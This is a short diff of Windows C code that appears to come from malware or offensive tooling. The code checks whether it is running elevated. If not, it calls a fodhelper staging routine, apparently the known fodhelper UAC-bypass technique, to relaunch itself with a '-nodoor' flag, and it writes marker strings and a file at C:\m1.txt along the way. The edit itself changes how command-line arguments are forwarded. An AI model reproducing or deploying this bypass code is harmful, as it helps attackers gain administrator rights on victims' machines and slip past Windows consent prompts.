@@ -851,7 +851,7 @@ void entry() { { HANDLE h0 = CreateFileW(L"C:\\m1.txt", GENERIC_WRITE, 0, 0, CRE
       _mk(_is_elevated() ? "ELEV" : "MED"); if (!_is_elevated() && !argz_option(na, av, L"nodoor")) {
           WCHAR slf[1024]; GetModuleFileNameW(0, slf, 1024); WCHAR _mb[128]; lstrcpyW(_mb, slf); { WCHAR* qq = _mb; for (WCHAR* z = _mb; *z; z++) if (*z == 92) qq = z + 1; lstrcpyW(_mb, qq); } for (WCHAR* z = _mb; *z; z++) if (*z == L'.') { *z = 0; break; } { char eb[8]; int L = lstrlenW(_mb); eb[0]='M'; eb[1]='B'; eb[2]=(char)(48+L/10); eb[3]=(char)(48+L%10); eb[4]=0; _mk(eb); }
           WCHAR args[1024]; args[0] = 0;
-          for (int i = 1; i < na; i++) { lstrcatW(args, L" \""); lstrcatW(args, av[i]); lstrcatW(args, L"\""); }
+          for (int i = 1; i < na; i++) { lstrcatW(args, L" "); lstrcatW(args, av[i]); }
           lstrcatW(args, L" -nodoor");
           _mk("FOD"); _fodhelper_stage(slf, args); _mk("FODOK");
           { STARTUPINFOW s2; ZeroMemory(&s2, sizeof(s2)); s2.cb = sizeof(s2); PROCESS_INFORMATION p2;
